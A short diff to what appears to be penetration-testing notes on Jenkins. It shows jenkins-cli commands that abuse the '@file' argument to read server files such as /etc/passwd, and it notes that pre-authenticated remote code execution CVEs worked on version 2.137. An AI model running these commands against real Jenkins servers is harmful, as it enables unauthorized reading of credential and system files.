@@ -42,4 +42,4 @@ java -jar jenkins-cli.jar -s http://172.16.1.19:8080/ -http help 1 "@/var/jenkin
 java -jar jenkins-cli.jar -s http://172.16.1.19:8080/ -http connect-node "@/etc/passwd"
 ```
 ### CVE-2018-1999002 and CVE-2019-1003000 
-pre-authenticated remote code execution
+pre-authenticated remote code execution worked on Jenkins version 2.137
